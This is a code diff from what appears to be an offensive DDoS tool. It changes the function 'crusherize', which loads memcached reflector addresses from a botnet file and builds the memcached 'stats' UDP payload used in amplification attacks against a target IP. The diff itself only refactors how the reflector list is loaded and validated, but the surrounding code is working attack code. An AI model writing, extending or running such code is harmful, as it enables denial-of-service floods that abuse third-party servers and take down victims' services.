@@ -26,13 +26,9 @@ memcached_file = "botnet/memcached.txt"
 def crusherize(ip, rounds):
     n=0
     try:
-        from core._botnet import load_botnet_file, warn_placeholders
-        reflectors, _empty, _all_placeholder = load_botnet_file(memcached_file)
-        if _empty:
-            print("[Error] [AI] [CRUSHER] botnet/memcached.txt is empty -> [Aborting!]")
-            return
-        if _all_placeholder:
-            warn_placeholders("CRUSHER", memcached_file, kind="memcached")
+        from core._botnet import roster_for
+        reflectors, _usable = roster_for("CRUSHER", memcached_file, kind="memcached")
+        if not _usable:
             return
         payload = b'\x00\x01\x00\x00\x00\x01\x00\x00stats\r\n'
         for x in range(int(rounds)):
